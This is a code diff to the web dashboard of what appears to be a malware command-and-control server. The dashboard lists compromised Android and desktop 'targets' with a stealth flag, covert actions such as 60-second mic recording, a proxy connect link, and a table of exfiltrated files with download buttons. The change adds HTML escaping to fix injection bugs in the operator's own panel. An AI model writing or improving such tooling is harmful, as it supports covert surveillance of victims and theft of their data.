@@ -229,6 +229,16 @@ function syncUploadsDirectory() {
 
 syncUploadsDirectory();
 
+function esc(str) {
+    if (str === null || str === undefined) return '';
+    return String(str)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#39;');
+}
+
 function getLocalTimezoneDisplay() {
     try {
         return Intl.DateTimeFormat().resolvedOptions().timeZone || 'SYSTEM_LOCAL';
@@ -695,8 +705,9 @@ app.get('/', (req, res) => {
     let devicesHtml = deviceList.length === 0 ?
         '<tr><td colspan="9" style="text-align: center; color: #888; padding: 20px;">NO ACTIVE TARGETS CONNECTED</td></tr>' :
         deviceList.map(d => {
-            const displayName = (d.alias && d.alias.trim()) ? d.alias.trim() : (d.brand || d.deviceId || 'samsung');
-            const subName = (d.alias && d.alias.trim()) ? ` (${d.brand || ''})` : '';
+            const rawAlias = (d.alias && d.alias.trim()) ? d.alias.trim() : '';
+            const displayName = rawAlias || d.brand || d.deviceId || 'samsung';
+            const subName = rawAlias ? ` (${esc(d.brand || '')})` : '';
 
             const ageSec = (Date.now() - new Date(d.lastSeen || 0).getTime()) / 1000;
             let statusBadge = '';
@@ -716,14 +727,14 @@ app.get('/', (req, res) => {
             const rawIp = d.ip || 'N/A';
             const port = d.port || '9191';
             const formattedEndpoint = rawIp.includes(':')
-                ? `<span style="white-space: nowrap !important; font-family: monospace;">[${rawIp}]:${port}</span>`
-                : `<span style="white-space: nowrap !important; font-family: monospace;">${rawIp}:${port}</span>`;
+                ? `<span style="white-space: nowrap !important; font-family: monospace;">[${esc(rawIp)}]:${esc(port)}</span>`
+                : `<span style="white-space: nowrap !important; font-family: monospace;">${esc(rawIp)}:${esc(port)}</span>`;
 
             const isDesktopTarget = (d.brand && (d.brand.toLowerCase().includes('win') || d.brand.toLowerCase().includes('darwin') || d.brand.toLowerCase().includes('mac') || d.brand.toLowerCase().includes('linux'))) ||
                                    (d.deviceId && (d.deviceId.toLowerCase().startsWith('win') || d.deviceId.toLowerCase().startsWith('dar') || d.deviceId.toLowerCase().startsWith('lin')));
 
             const actionsDropdownHtml = isDesktopTarget ? '' : `
-                        <select onchange="dispatchQuickCommand('${d.deviceId}', this.value); this.selectedIndex=0;" style="background: rgba(0,242,255,0.08) !important; color: var(--neon-cyan) !important; border: 1px solid var(--neon-cyan) !important; font-size: 0.65rem !important; padding: 4px 6px !important; border-radius: 6px !important; cursor: pointer; outline: none; width: auto !important; height: auto !important;">
+                        <select onchange="dispatchQuickCommand('${esc(d.deviceId)}', this.value); this.selectedIndex=0;" style="background: rgba(0,242,255,0.08) !important; color: var(--neon-cyan) !important; border: 1px solid var(--neon-cyan) !important; font-size: 0.65rem !important; padding: 4px 6px !important; border-radius: 6px !important; cursor: pointer; outline: none; width: auto !important; height: auto !important;">
                             <option value="" disabled selected>⚡ ACTIONS</option>
                             <option value="mic">🎙️ Record Mic (60s)</option>
                             <option value="flashlight">🔦 Toggle Flashlight</option>
@@ -738,17 +749,17 @@ app.get('/', (req, res) => {
             <tr>
                 <td style="font-family: monospace; color: var(--neon-cyan); white-space: nowrap !important; vertical-align: middle;">
                     <div style="display: inline-flex; align-items: center; gap: 5px; vertical-align: middle;">
-                        <span onclick="renameDevice('${d.deviceId}', '${(d.alias || '').replace(/'/g, "\\'")}')" style="cursor:pointer; font-size:0.6rem; opacity:0.75; transition:opacity 0.2s; line-height:1; user-select:none;" onmouseover="this.style.opacity=1" onmouseout="this.style.opacity=0.75" title="Rename Target">✏️</span>
-                        <span>${displayName}</span><span style="color:#666; font-size:0.68rem;">${subName}</span>
+                        <span onclick="renameDevice('${esc(d.deviceId)}', '${esc((d.alias || '').replace(/'/g, "\\'"))}')" style="cursor:pointer; font-size:0.6rem; opacity:0.75; transition:opacity 0.2s; line-height:1; user-select:none;" onmouseover="this.style.opacity=1" onmouseout="this.style.opacity=0.75" title="Rename Target">✏️</span>
+                        <span>${esc(displayName)}</span><span style="color:#666; font-size:0.68rem;">${esc(subName)}</span>
                     </div>
                 </td>
-                <td style="vertical-align: middle; white-space: nowrap !important;">${d.model || 'SM-F731W'}</td>
-                <td style="vertical-align: middle; white-space: nowrap !important;">${isDesktopTarget ? (d.os || 'Desktop') : 'Android ' + (d.os || '16')}</td>
-                <td style="vertical-align: middle; white-space: nowrap !important;">${d.battery || '100%'}</td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">${esc(d.model || 'SM-F731W')}</td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">${isDesktopTarget ? esc(d.os || 'Desktop') : 'Android ' + esc(d.os || '16')}</td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">${esc(d.battery || '100%')}</td>
                 <td style="font-family: monospace; color: var(--neon-green); vertical-align: middle; white-space: nowrap !important;">${formattedEndpoint}</td>
                 <td style="vertical-align: middle;">${statusBadge}</td>
                 <td style="vertical-align: middle;">${d.stealth ? '<span style="color:var(--neon-orange)">STEALTH</span>' : '<span style="color:var(--neon-green)">NORMAL</span>'}</td>
-                <td class="c2-last-seen" data-ts="${d.lastSeen || ''}" style="font-size: 0.72rem; color: #aaa; vertical-align: middle;">${formatTime(d.lastSeen)}</td>
+                <td class="c2-last-seen" data-ts="${esc(d.lastSeen || '')}" style="font-size: 0.72rem; color: #aaa; vertical-align: middle;">${esc(formatTime(d.lastSeen))}</td>
                 <td style="vertical-align: middle; white-space: nowrap;">
                     <div style="display: inline-flex; align-items: center; gap: 8px;">
                         <a href="/proxy/?deviceId=${encodeURIComponent(d.deviceId)}" style="background: var(--neon-cyan); color: #000; padding: 5px 10px; border-radius: 6px; text-decoration: none; font-weight: bold; font-size: 0.65rem; display: inline-block;">CONNECT</a>
@@ -764,20 +775,19 @@ app.get('/', (req, res) => {
         exfiltratedFiles.map(f => {
             const devObj = devices.get(f.deviceId);
             const devLabel = devObj ? ((devObj.alias && devObj.alias.trim()) ? devObj.alias.trim() : (devObj.brand || f.deviceId)) : f.deviceId;
-            const durText = f.duration ? ` &bull; DUR: ${f.duration}` : '';
             return `
             <tr>
                 <td style="font-family: monospace; color: var(--neon-cyan); vertical-align: middle;">
-                    <div>${f.originalName}</div>
-                    <div class="c2-timestamp" data-ts="${f.timestamp}" style="font-size: 0.62rem; color: var(--neon-green); opacity: 0.85; margin-top: 2px;">${f.timestamp}</div>
+                    <div>${esc(f.originalName)}</div>
+                    <div class="c2-timestamp" data-ts="${esc(f.timestamp)}" style="font-size: 0.62rem; color: var(--neon-green); opacity: 0.85; margin-top: 2px;">${esc(f.timestamp)}</div>
                 </td>
-                <td style="vertical-align: middle; color: #aaa;">${devLabel}</td>
-                <td style="vertical-align: middle; font-family: monospace;">${formatFileSize(f.size)}</td>
-                <td class="c2-timestamp" data-ts="${f.timestamp}" style="font-size: 0.68rem; color: #aaa; vertical-align: middle;">${f.timestamp}</td>
+                <td style="vertical-align: middle; color: #aaa;">${esc(devLabel)}</td>
+                <td style="vertical-align: middle; font-family: monospace;">${esc(formatFileSize(f.size))}</td>
+                <td class="c2-timestamp" data-ts="${esc(f.timestamp)}" style="font-size: 0.68rem; color: #aaa; vertical-align: middle;">${esc(f.timestamp)}</td>
                 <td style="vertical-align: middle; white-space: nowrap;">
                     <div style="display: inline-flex; align-items: center; gap: 6px;">
-                        <a href="/c2/downloads/${f.filename}" download="${f.originalName}" style="background: var(--neon-green); color: #000; padding: 5px 12px; border-radius: 6px; text-decoration: none; font-weight: bold; font-size: 0.65rem; display: inline-block;">DOWNLOAD</a>
-                        <button onclick="deleteExfil('${f.id}')" style="background: rgba(255,49,49,0.15) !important; border: 1px solid var(--danger) !important; color: var(--danger) !important; padding: 5px 12px !important; border-radius: 6px !important; font-weight: bold !important; font-size: 0.65rem !important; cursor: pointer; outline: none; margin: 0 !important; width: auto !important; height: auto !important; display: inline-block !important;">DELETE</button>
+                        <a href="/c2/downloads/${encodeURIComponent(f.filename)}" download="${esc(f.originalName)}" style="background: var(--neon-green); color: #000; padding: 5px 12px; border-radius: 6px; text-decoration: none; font-weight: bold; font-size: 0.65rem; display: inline-block;">DOWNLOAD</a>
+                        <button onclick="deleteExfil('${esc(f.id)}')" style="background: rgba(255,49,49,0.15) !important; border: 1px solid var(--danger) !important; color: var(--danger) !important; padding: 5px 12px !important; border-radius: 6px !important; font-weight: bold !important; font-size: 0.65rem !important; cursor: pointer; outline: none; margin: 0 !important; width: auto !important; height: auto !important; display: inline-block !important;">DELETE</button>
                     </div>
                 </td>
             </tr>
